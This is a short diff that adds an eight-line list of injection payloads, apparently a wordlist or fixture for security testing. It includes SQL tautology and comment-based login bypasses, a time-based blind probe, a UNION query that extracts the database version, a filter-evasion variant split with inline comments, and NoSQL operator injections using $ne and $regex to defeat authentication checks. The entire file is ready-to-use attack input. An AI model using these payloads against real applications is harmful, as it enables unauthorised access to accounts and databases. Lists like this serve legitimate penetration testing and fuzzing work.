@@ -1,0 +1,8 @@
+' OR '1'='1
+' OR 1=1-- -
+1' AND SLEEP(5)-- -
+' UNION SELECT NULL,version(),NULL-- -
+admin'-- -
+{"$ne": null}
+{"username":{"$regex":"^a"},"password":{"$ne":""}}
+' UNI/**/ON SEL/**/ECT 1,2,3-- -
